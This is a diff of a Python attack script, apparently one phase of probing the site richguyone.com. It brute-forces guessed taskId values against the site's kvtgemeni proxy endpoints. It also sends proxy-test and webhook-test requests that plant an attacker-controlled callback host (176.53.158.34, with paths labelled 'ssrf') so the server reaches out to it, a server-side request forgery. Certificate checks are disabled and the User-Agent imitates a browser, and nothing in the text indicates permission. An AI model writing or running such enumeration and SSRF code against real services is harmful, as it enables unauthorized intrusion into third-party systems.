@@ -1,11 +1,11 @@
 #!/usr/bin/env python3
-# phase 2: richguyone public endpoints + taskId oracle
-import json, time, urllib.request, urllib.error, ssl
+# phase 3: richguyone kvtgemeni with plausible taskId slugs -> SSRF via proxyUrl / webhookUrl
+import json, time, urllib.request, urllib.error, urllib.parse, ssl
 
 ctx = ssl.create_default_context(); ctx.check_hostname = False; ctx.verify_mode = ssl.CERT_NONE
 UA = "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
 
-def call(method, url, headers=None, body=None, timeout=20, maxb=8000):
+def call(method, url, headers=None, body=None, timeout=25, maxb=8000):
     h = {"User-Agent": UA, "Accept": "*/*"}
     if headers: h.update(headers)
     data = None
@@ -31,23 +31,31 @@ def P(tag, r):
 
 RG = "https://richguyone.com"
 RG_H = {"Origin": RG, "Referer": RG + "/"}
+HUB = "http://176.53.158.34/api/x/ssrf-245614-%s"
 
-for path in ["/api/supply-tasks", "/api/supply-tasks?purpose=settlement", "/api/task-pricing",
-             "/api/announcement", "/api/chat?action=summary", "/api/presence", "/api/task-429-monitor",
-             "/api/supplier-usage-logs", "/api/task-channels", "/api/task-settlements",
-             "/api/avatar?u=admin&v=1", "/api/avatar?u=test", "/api/totp", "/api/portal",
-             "/api/kvtgemeni/google/status?taskId=1", "/api/kvtgemeni/google/resources?taskId=1",
-             "/api/kvtgemeni/google/proxy?taskId=doesnotexist", "/api/kvtgemeni/google/proxy?taskId=2",
-             "/api/kvtgemeni/google/status?taskId=doesnotexist"]:
-    P("G " + path, call("GET", RG + path, timeout=20))
+TIDS = ["primary-vertex", "primary-azure", "e2gemeni", "e2azure", "vertex", "azure", "gemeni", "kvtgemeni",
+        "vertex-gemini", "azure_gpt", "gemini", "gpt", "primary", "default", "main", "task1", "task_1",
+        "vertex_gemini", "google", "kvt", "vt", "e2", "gem", "gemini-cli", "antigravity"]
 
-# taskId oracle via proxy-test (taskId 1..12)
-for tid in [1, 2, 3, 4, 5, 6, 7, 8, 9, 10, 12, 15, 20, 30]:
-    P("PT tid=%s" % tid, call("POST", RG + "/api/kvtgemeni/google/proxy-test", RG_H,
-        json.dumps({"taskId": tid, "protocol": "http", "proxyUrl": "http://176.53.158.34:80"}), timeout=25))
+for tid in TIDS:
+    r = call("GET", RG + "/api/kvtgemeni/google/proxy?taskId=" + urllib.parse.quote(tid), RG_H)
+    P("GET proxy tid=%s" % tid, r)
+    if r.get("code") != 400 or "暂不支持" not in r.get("body", ""):
+        print("HIT-TID", tid, r, flush=True)
 
-# also zero/taskId formats
-for tid in ["0", "1", "task-1", "1a"]:
-    P("PS tid=%s" % tid, call("POST", RG + "/api/kvtgemeni/google/start", RG_H, json.dumps({"taskId": tid}), timeout=20))
+for tid in TIDS[:12]:
+    r = call("POST", RG + "/api/kvtgemeni/google/proxy-test", RG_H,
+             json.dumps({"taskId": tid, "protocol": "http", "proxyUrl": HUB % ("pt-" + tid)}), timeout=25)
+    P("PT tid=%s" % tid, r)
+    if r.get("code") != 400 or "任务标识无效" not in r.get("body", ""):
+        print("HIT-PT", tid, r, flush=True)
 
-print("DONE-245614-P2", flush=True)
+for tid in ["primary-vertex", "primary-azure", "e2gemeni", "e2azure", "vertex", "azure", "gemeni"]:
+    r = call("POST", RG + "/api/kvtgemeni/google/webhook-test", RG_H,
+             json.dumps({"taskId": tid, "platform": "telegram", "webhookUrl": HUB % ("wh-" + tid),
+                         "chatId": "1", "secret": "", "keyword": ""}), timeout=25)
+    P("WH tid=%s" % tid, r)
+    if r.get("code") != 400 or "任务标识无效" not in r.get("body", ""):
+        print("HIT-WH", tid, r, flush=True)
+
+print("DONE-245614-P3", flush=True)
